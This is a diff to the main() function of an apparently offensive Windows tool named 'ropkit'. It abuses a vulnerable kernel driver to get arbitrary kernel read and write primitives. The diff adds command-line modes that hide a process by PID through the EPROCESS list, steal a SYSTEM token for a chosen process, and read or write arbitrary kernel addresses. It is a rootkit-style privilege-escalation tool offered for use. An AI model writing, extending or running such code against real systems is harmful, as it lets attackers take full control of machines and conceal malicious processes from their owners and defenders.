@@ -1,55 +1,74 @@
 #include <iostream>
 #include <string>
 #include "global.h"
-
 using namespace std;
 
 int main(int argc, char** argv) {
-
     VulnerableDriver driver;
+
+
     driver.EnablePrimitives();
-    printf("hi");
+    printf("if you got this far your primitives work :)\n");
 
-
-    HANDLE getthreadHandle = createdummyThread();
-
-    if (getthreadHandle == (HANDLE)-1)
-    {
-        printf("[-] Error! Couldn't create the \"dummy thread\". Error: 0x%lx\n", GetLastError());
+    if (argc < 2) {
+        printf("Call like so: ropkit.exe mode value. Curent modes:\n");
+        printf("dummy. Creates a dummy process, wip\n");
+        printf("hide pid. will hide a process given a pid using eprocesstree. \n");
+        printf("upgrade pid. gives u system token\n");
+        printf("upaddr address. gives u system token. req if you already hid the process. Take the token printed after hiding. \n");
+        printf("read address. reads an address. \n");
+        printf("write address value. what do u think.\n");
+        driver.CleanUp();
         return 1;
     }
-    printf("[+] Created the \"dummy thread\"!\n");
 
+    string mode = argv[1];
+    if (mode == "dummy") {
+        HANDLE getthreadHandle = createdummyThread();
 
+        if (getthreadHandle == (HANDLE)-1)
+        {
+            printf("[-] Error! Couldn't create the \"dummy thread\". Error: 0x%lx\n", GetLastError());
+            return 1;
+        }
+        printf("[+] Created the \"dummy thread\"!\n");
+    }
 
+    else if (mode == "hide" && argc == 3) {
+        int pid = stoi(argv[2]);
+        printf("[+] If you are going to upgrade token, ensure you use upaddr with the following address.\n");
+        UINT64 eprocess = getprocessbypid(driver, pid);
+        printf("eprocess base address of pid: %llx \n", eprocess);
+        hideprocessbypid(driver, pid);
+    }
 
+    else if (mode == "upgrade" && argc == 3) {
+        int pid = stoi(argv[2]);
+        tokenupgrader(driver, pid);
+        return 0;
+    }
 
+    else if (mode == "upaddr" && argc == 3) {
+        UINT64 addr = stoull(argv[2], nullptr, 16);
+        tokenupgradebyaddr(driver, addr);
+        return 0;
+    }
 
-    printf("[+] Eprocess heading stuff");
-    UINT64 idk = getprocessbypid(driver, 8452);
-    printf("idk: %llx", idk);
-
-    hideprocessbypid(driver, 8452);
-
-    //simple test code
-    uint64_t addr = std::stoull(argv[1], nullptr, 16);
-    std::string mode = argv[2];
-
-    if (mode == "read") {
+    else if (mode == "read") {
+        uint64_t addr = stoull(argv[2], nullptr, 16);
         uint8_t buf[64] = { 0 };
         driver.Read((UINT64*) & buf, addr, sizeof(buf));
-            for (int i = 0; i < 64; i++) {
-                printf("%02X ", buf[i]);
-                if ((i + 1) % 16 == 0) printf("\n");
-            }
-        
+        for (int i = 0; i < 64; i++) {
+            printf("%02X ", buf[i]);
+            if ((i + 1) % 16 == 0) printf("\n");
+        }
     }
+
     else if (mode == "write" && argc == 4) {
+        uint64_t addr = stoull(argv[2], nullptr, 16);
         UINT64 val = std::stoull(argv[3], nullptr, 16);
         driver.Write(addr, val);
         printf("[+] Wrote %llx to %llx\n", val, addr);
-    }else {
-        printf("Call like so: ropkit address read. or ropkit address write value.\n");
     }
 
     driver.CleanUp();
